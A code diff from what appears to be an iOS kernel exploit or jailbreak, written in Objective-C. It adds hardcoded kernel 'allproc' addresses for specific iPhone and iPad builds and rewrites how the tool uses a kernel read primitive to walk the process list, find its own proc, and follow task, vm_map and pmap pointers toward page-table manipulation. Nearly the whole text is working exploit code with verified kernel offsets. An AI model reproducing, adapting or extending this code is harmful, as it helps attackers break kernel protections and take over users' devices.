@@ -214,18 +214,19 @@ typedef struct {
     uint64_t apertureCountPointer;
     uint64_t apertureTablePointer;
     uint64_t socketDebug;
+    uint64_t allproc;
 } KRWSocketTarget;
 
 static const KRWSocketTarget kSocketTargets[] = {
     {"ipad16,1-24B156", 0xfffffff00b4642e8ULL,
      0xfffffff007d9b8c8ULL, 0xfffffff007d9b8d0ULL,
-     0xfffffff00b424478ULL},
+     0xfffffff00b424478ULL, 0xfffffff00b424640ULL},
     // SE references: proc_find at 0xfffffff00a665d84, physical lookup at
     // 0xfffffff00a9886f4/0xfffffff00a988708, and sbappendstream at
     // 0xfffffff00a6edbcc.
     {"iphone12,8-24B156", 0xfffffff00acff058ULL,
      0xfffffff007c631b8ULL, 0xfffffff007c631c0ULL,
-     0xfffffff00acc0038ULL},
+     0xfffffff00acc0038ULL, 0xfffffff00acc0200ULL},
     // A14 / iPhone13,1 / 24A446, recovered from the exact fileset kernelcache
     // via cross-build matching against the 24B156 targets:
     //   pidHashDescriptor 0xfffffff00ad73298: PID-hash insert path at
@@ -238,7 +239,8 @@ static const KRWSocketTarget kSocketTargets[] = {
     //     0xfffffff00a7356c0 passes the "socket_debug" string and this
     //     address (adrp x2, 0x5ff000; add x2, x2, #0x3b8); static value 0.
     {"iphone13,1-24A446", 0xfffffff00ad73298ULL,
-     0xfffffff007c53540ULL, 0xfffffff007c53548ULL, 0xfffffff00ad343b8ULL},
+     0xfffffff007c53540ULL, 0xfffffff007c53548ULL, 0xfffffff00ad343b8ULL,
+     0xfffffff00ad34580ULL},
 };
 
 static const KRWSocketTarget *SocketTargetForProfile(
@@ -4905,65 +4907,35 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // The app chooses one locked 16 KiB page. The kernel owns its
             // page table. Walk three entries and accept a physical-aperture
             // alias only if the app's marker reads back from that address.
-            uint64_t descriptor = 0;
-            if (!readWord(target->pidHashDescriptor + self.slide,
-                          &descriptor, @"process hash descriptor")) break;
-            unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
-            if (shift < 32 || shift > 63) {
-                failure = @"process hash descriptor has an invalid shift";
-                break;
-            }
-            uint64_t mask = UINT64_MAX >> shift;
-            // A14's proc_find restores the table's high byte with
-            // `orr x9, x9, #0xff000000000000` (bits 48..55), not the
-            // 0x00ff000000000000 (bits 40..47) the 42-bit-VA Duo layout
-            // uses. Matching the 39-bit-VA immediate keeps the hash table
-            // pointer canonical on iPhone13,1.
-            uint64_t hashTable =
-                descriptor | UINT64_C(0xff000000000000);
-            uint64_t index = SocketPIDHash((uint32_t)getpid()) & mask;
-            [self emit:[NSString stringWithFormat:
-                @"PIDHASH_DIAG pid=%d descriptor=%@ shift=%u mask=0x%llx table=%@ index=%llu bucket=%@",
-                getpid(), Hex64(descriptor), shift,
-                (unsigned long long)mask, Hex64(hashTable),
-                (unsigned long long)index, Hex64(hashTable + index * 8)]];
-            if (mask < 7 || mask > UINT32_MAX ||
-                (mask & (mask + 1)) != 0 ||
-                !IsSocketPreflightPointer(hashTable) ||
-                (hashTable & 7) != 0 ||
-                index + 5 > mask) {
-                failure = @"process hash bucket is outside its guarded table";
-                break;
-            }
-            uint64_t rawLink = 0;
-            if (!readWord(hashTable + index * 8, &rawLink,
-                          @"process hash bucket")) break;
-            for (unsigned depth = 0; depth < 16 && rawLink; ++depth) {
-                uint64_t link = SocketPreflightPointer(rawLink);
-                uint64_t pidWord = 0;
-                [self emit:[NSString stringWithFormat:
-                    @"PIDHASH_WALK depth=%u rawLink=%@ link=%@",
-                    depth, Hex64(rawLink), Hex64(link)]];
-                // A14 (39-bit VA) proc layout: p_hash LIST_ENTRY at +0x10,
-                // p_pid at +0x28.  The bucket stores &proc->p_hash, so
-                // pid = link + 0x18 and proc = link - 0x10.  (The +0xa0 /
-                // +0x60 layout was the arm64e Duo kernel.)
-                if (!IsSocketPreflightPointer(link) ||
-                    (link & 7) != 0 || link < 0x10 ||
-                    !readWord(link + 0x18, &pidWord,
-                              @"process hash PID")) break;
-                [self emit:[NSString stringWithFormat:
-                    @"PIDHASH_WALK depth=%u pidWord=0x%08x self=%d",
-                    depth, (uint32_t)pidWord, getpid()]];
-                if ((uint32_t)pidWord == (uint32_t)getpid()) {
-                    selfProc = link - 0x10;
-                    break;
+            // lara-f2 verified proc layout on 24A446/A14:
+            //   proc->p_pid @ 0x60, p_list.le_next @ 0x00,
+            //   proc->p_proc_ro @ 0x18, proc_ro->pr_task @ 0x8,
+            //   task->map @ 0x28, vm_map->pmap @ 0x58.
+            // Walk allproc to find our process instead of the PID hash.
+            {
+                uint64_t rawHead = 0;
+                if (!readWord(target->allproc + self.slide, &rawHead,
+                              @"allproc head")) break;
+                uint64_t proc = SocketPreflightPointer(rawHead);
+                for (unsigned depth = 0; depth < 4096 &&
+                     IsSocketPreflightPointer(proc); ++depth) {
+                    uint64_t pidWord = 0;
+                    if (!readWord(proc + 0x60, &pidWord,
+                                  @"process PID")) break;
+                    if ((uint32_t)pidWord == (uint32_t)getpid()) {
+                        selfProc = proc;
+                        break;
+                    }
+                    uint64_t nextRaw = 0;
+                    if (!readWord(proc + 0x0, &nextRaw,
+                                  @"process list next")) break;
+                    uint64_t next = SocketPreflightPointer(nextRaw);
+                    if (!IsSocketPreflightPointer(next) || next == proc) break;
+                    proc = next;
                 }
-                if (!readWord(link, &rawLink,
-                              @"process hash collision link")) break;
             }
             if (!selfProc) {
-                failure = failure ?: @"app PID is absent from its process hash bucket";
+                failure = @"app PID is absent from the allproc list";
                 break;
             }
             uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
@@ -4974,55 +4946,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                              @"process read-only data")) break;
             [self emit:[NSString stringWithFormat:
                 @"PT_DIAG procRO=%@", Hex64(procRO)]];
-            if (!readPointer(procRO + 0x10, &task, @"app task")) break;
+            if (!readPointer(procRO + 0x8, &task, @"app task")) break;
             [self emit:[NSString stringWithFormat:
                 @"PT_DIAG task=%@", Hex64(task)]];
-            {
-                NSMutableArray<NSString *> *hits = [NSMutableArray array];
-                NSMutableArray<NSNumber *> *candPtrs = [NSMutableArray array];
-                NSMutableArray<NSNumber *> *candOffs = [NSMutableArray array];
-                for (uint64_t off = 0; off < 0x200; off += 8) {
-                    uint64_t v = 0;
-                    if (!readWord(task + off, &v, @"task scan")) break;
-                    uint64_t sv = SocketPreflightPointer(v);
-                    if (IsSocketPreflightPointer(sv)) {
-                        [candPtrs addObject:@(sv)];
-                        [candOffs addObject:@(off)];
-                        [hits addObject:[NSString stringWithFormat:
-                            @"0x%llx=%@", (unsigned long long)off, Hex64(sv)]];
-                    }
-                }
-                [self emit:[NSString stringWithFormat:
-                    @"TASKSCAN hits=[%@]",
-                    [hits componentsJoinedByString:@", "]]];
-                // For each candidate pointer, scan its first 0x100 bytes for
-                // kernel pointers to identify which one is a vm_map.
-                NSMutableArray<NSString *> *candOut = [NSMutableArray array];
-                for (NSUInteger ci = 0; ci < candPtrs.count; ci++) {
-                    uint64_t p = candPtrs[ci].unsignedLongLongValue;
-                    uint64_t o = candOffs[ci].unsignedLongLongValue;
-                    NSMutableArray<NSString *> *cs = [NSMutableArray array];
-                    for (uint64_t off2 = 0; off2 < 0x100; off2 += 8) {
-                        uint64_t v2 = 0;
-                        if (!readWord(p + off2, &v2, @"cand scan")) break;
-                        uint64_t sv2 = SocketPreflightPointer(v2);
-                        if (IsSocketPreflightPointer(sv2)) {
-                            [cs addObject:[NSString stringWithFormat:
-                                @"0x%llx=%@", (unsigned long long)off2, Hex64(sv2)]];
-                        }
-                    }
-                    if (cs.count > 0) {
-                        [candOut addObject:[NSString stringWithFormat:
-                            @"[task+0x%llx->%@: %@]",
-                            (unsigned long long)o, Hex64(p),
-                            [cs componentsJoinedByString:@","]]];
-                    }
-                }
-                [self emit:[NSString stringWithFormat:
-                    @"CANDSCAN %@",
-                    [candOut componentsJoinedByString:@" "]]];
-            }
-            if (!readPointer(task + 0x90, &map, @"app map")) break;
+            if (!readPointer(task + 0x28, &map, @"app map")) break;
             [self emit:[NSString stringWithFormat:
                 @"PT_DIAG map=%@", Hex64(map)]];
             if (!readPointer(map + 0x58, &pmap, @"app pmap")) break;
